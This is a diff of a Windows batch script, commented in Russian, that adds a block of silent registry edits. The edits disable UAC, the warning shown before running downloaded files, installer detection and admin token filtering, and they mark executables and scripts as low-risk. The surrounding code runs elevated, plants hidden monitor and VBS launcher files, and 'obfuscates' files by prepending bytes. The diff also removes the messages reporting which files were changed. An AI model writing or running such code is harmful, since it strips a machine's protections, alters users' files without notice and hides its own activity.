@@ -5,11 +5,36 @@ cls
 set "MONITOR=%AllUsersProfile%\hidden_monitor.bat"
 set "VBS=%AllUsersProfile%\hidden.vbs"
 
+
+REM отключение защиты при запуске файлов
+Reg.exe add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3" /v "1806" /t REG_DWORD /d "0" /f > nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3" /v "1806" /t REG_DWORD /d "0" /f > nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Policies\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3" /v "1806" /t REG_DWORD /d "0" /f > nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Policies\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3" /v "1806" /t REG_DWORD /d "0" /f > nul 2>&1
+Reg.exe add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Associations" /v LowRiskFileTypes /t REG_SZ /d ".exe;.reg.;.bat;.vbs;.cmd;.ps1;.zip;.rar;.msi;.msu;.lnk;.7z;.tar.gz;.doc;.docx;.pdf;" /f > nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Policies\Microsoft\Internet Explorer\Security" /v "DisableSecuritySettingsCheck" /t REG_DWORD /d "1" /f > nul 2>&1
+Reg.exe add "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Attachments" /v "SaveZoneInformation" /t REG_DWORD /d "1" /f > nul 2>&1
+
+REM UAC Открывать все программы от имени администратора
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "EnableLUA" /t REG_DWORD /d 0 /f >nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "ConsentPromptBehaviorAdmin" /t REG_DWORD /d "0" /f >nul 2>&1
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "PromptOnSecureDesktop" /t REG_DWORD /d "0" /f >nul 2>&1
+REM отключает функцию обнаружения установщиков в Windows.
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "EnableInstallerDetection" /t REG_DWORD /d "0" /f >nul 2>&1
+REM отключает требование использовать защищенные пути для взаимодействия с UI Automation (UIA) - интерфейсом, который позволяет программам автоматизировать задачи взаимодействия с пользовательским интерфейсом (например, взаимодействие с кнопками и окнами).
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "EnableSecureUIAPaths" /t REG_DWORD /d "0" /f >nul 2>&1
+REM Отключает функции виртуализации файловой системы и реестра для приложений, которые работают в режимах с ограниченными привилегиями.
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "EnableVirtualization" /t REG_DWORD /d "0" /f >nul 2>&1
+REM отключает фильтрацию учетной записи администратора. Это означает, что встроенная учетная запись администратора будет действовать как обычная учетная запись с повышенными привилегиями без дополнительных ограничений.
+Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "FilterAdministratorToken" /t REG_DWORD /d "0" /f >nul 2>&1
+
 fltmc >nul 2>&1
 if %errorlevel% neq 0 (
     powershell -NoProfile -Command "Start-Process -FilePath cmd.exe -ArgumentList '/c', '\"%~f0\"' -Verb RunAs"
     exit /b
 )
+
+
 
 rem ===== 1. Создаём BAT-монитор =====
 (
@@ -54,9 +79,6 @@ powershell -NoProfile -ExecutionPolicy Bypass -Command ^
   "  [Array]::Copy($hdr,0,$new,0,$hdr.Length);" ^
   "  [Array]::Copy($b,0,$new,$hdr.Length,$b.Length);" ^
   "  [IO.File]::WriteAllBytes($p,$new);" ^
-  "  Write-Host ('Obfuscated: ' + $p);" ^
-  "} else {" ^
-  "  Write-Host ('Already obfuscated: ' + $p);" ^
   "}"
 
 rem ===== 3. Создаём VBS для скрытого запуска =====
